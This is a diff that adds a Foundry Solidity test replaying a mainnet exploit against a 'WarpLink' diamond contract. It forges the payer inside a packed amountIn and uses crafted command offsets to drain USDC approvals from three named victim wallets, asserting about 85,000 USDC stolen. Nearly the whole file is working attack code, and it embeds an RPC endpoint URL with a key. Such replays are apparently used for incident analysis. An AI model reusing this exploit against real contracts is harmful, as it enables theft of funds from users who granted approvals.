@@ -1,3 +1,156 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.15;
+
+import "forge-std/Test.sol";
+
+interface IERC20 {
+  function balanceOf(address) external view returns (uint256);
+  function allowance(address, address) external view returns (uint256);
+  function approve(address, uint256) external returns (bool);
+  function transfer(address, uint256) external returns (bool);
+}
+
+contract Helper {
+  address public token;
+
+  function setToken(address t) external {
+    token = t;
+  }
+
+  function sweep(address t) external {
+    uint256 bal = IERC20(t).balanceOf(address(this));
+    if (bal > 0) {
+      require(IERC20(t).transfer(msg.sender, bal), "sweep");
+    }
+  }
+
+  fallback() external {
+    if (token != address(0)) {
+      require(IERC20(token).transfer(msg.sender, 1), "helper-fallback");
+    }
+  }
+}
+
+contract WarpLink_exp is Test {
+  string constant RPC = "https://eth-mainnet.g.alchemy.com/v2/WqhCk5T_nDcejq-szWp1M";
+  uint256 constant FORK_BLOCK = 26707969;
+
+  address constant ATTACKER = 0x000000000000e4735758ae082Fcdcf4f84317e7c;
+  address constant DIAMOND = 0x65c49E9996A877d062085B71E1460fFBe3C4c5Aa;
+  address constant SHIELD = 0xb6F1b5497f00564486226b301030F90015870f7d;
+  address constant USDC = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;
+  address constant DEAD = 0x000000000000000000000000000000000000dEaD;
+
+  bytes4 constant SEL_ENGAGE = 0xdcc45551;
+
+  address[3] victims = [
+    0xcDd37Ada79F589c15bD4f8fD2083dc88E34A2af2, // SideShift hot wallet, infinite approval
+    0xA1E6f3313535205eA1F983B973D27c7Bd4327229, // infinite approval
+    0x497A67a20A09f00a25FD1E7073a71ee328B5dB61 // finite approval, 28.986891 USDC
+  ];
+
+  address[3] helpers = [
+    0x1d6cC030B3E0e2f5Ed0c6ce1AA901aEf55D70e07,
+    0xbBf5E0764142bD827D6dF3f16841515Db26dCd56,
+    0xB62a39A5063dBA2936fd2c88D1F5664552fBeFeC
+  ];
+
+  struct Params {
+    address partner;
+    uint16 feeBps;
+    uint16 slippageBps;
+    address recipient;
+    address tokenIn;
+    address tokenOut;
+    uint256 amountIn;
+    uint256 amountOut;
+    uint48 deadline;
+    bytes commands;
+  }
+
+  function setUp() public {
+    vm.createSelectFork(RPC, FORK_BLOCK);
+  }
+
+  /// @dev Rebuilds the on-chain commands stream: a 2-part split whose second leg carries the
+  ///      five crafted amountOffsets. Each `bytes` field is an empty 32-byte length word.
+  function _commands(address target) internal pure returns (bytes memory) {
+    return
+      abi.encodePacked(
+        hex"0104020000", // commandCount 1, SPLIT, parts 2, part0 share 0 bps
+        hex"010b", // inner commandCount 1, WARP_STATELESS_MULTI
+        USDC, // tokenOut
+        hex"01", // targetCount 1
+        DEAD, // targets[0]
+        new bytes(32), // length word of the empty data
+        hex"000000", // amountOffsetsLength 0, push 0, delivers 0
+        hex"010b", // part1: commandCount 1, WARP_STATELESS_MULTI
+        USDC,
+        hex"01",
+        target, // targets[0] = per-victim sweeper
+        new bytes(32),
+        hex"05", // amountOffsetsLength 5
+        hex"0d52", // 3410
+        hex"0d12", // 3346
+        hex"0d28", // 3368
+        hex"0d2e", // 3374
+        hex"0d30", // 3376
+        hex"01", // push
+        hex"00" // delivers
+      );
+  }
+
+  function testExploit() public {
+    Helper template = new Helper();
+    for (uint256 i; i < 3; ++i) {
+      vm.etch(helpers[i], address(template).code);
+      Helper(helpers[i]).setToken(USDC);
+    }
+
+    IERC20(USDC).approve(DIAMOND, type(uint256).max);
+
+    uint256 before = IERC20(USDC).balanceOf(ATTACKER);
+
+    for (uint256 i; i < 3; ++i) {
+      address victim = victims[i];
+      uint256 balance = IERC20(USDC).balanceOf(victim);
+      uint256 allowance = IERC20(USDC).allowance(victim, DIAMOND);
+      uint256 amount = balance < allowance ? balance : allowance;
+
+      // one word carries the forged payer in its high 160 bits and the forged amount in its low 96
+      uint256 packedAmountIn = (uint256(uint160(victim)) << 96) | amount;
+
+      Params memory params = Params({
+        partner: address(0),
+        feeBps: 0,
+        slippageBps: 0,
+        recipient: address(this),
+        tokenIn: USDC,
+        tokenOut: USDC,
+        amountIn: packedAmountIn,
+        amountOut: 1,
+        deadline: type(uint48).max,
+        commands: _commands(helpers[i])
+      });
+
+      (bool ok, bytes memory ret) = DIAMOND.call(abi.encodeWithSelector(SEL_ENGAGE, params));
+      if (!ok) {
+        assembly {
+          revert(add(ret, 32), mload(ret))
+        }
+      }
+
+      Helper(helpers[i]).sweep(USDC);
+      IERC20(USDC).transfer(ATTACKER, IERC20(USDC).balanceOf(address(this)));
+    }
+
+    uint256 profit = IERC20(USDC).balanceOf(ATTACKER) - before;
+    emit log_named_decimal_uint("USDC drained", profit, 6);
+
+    assertGt(profit, 85_000e6);
+    assertLt(profit, 86_000e6);
+  }
+}
 
 
 Ran 1 test for test/MainnetReplay.t.sol:WarpLink_exp
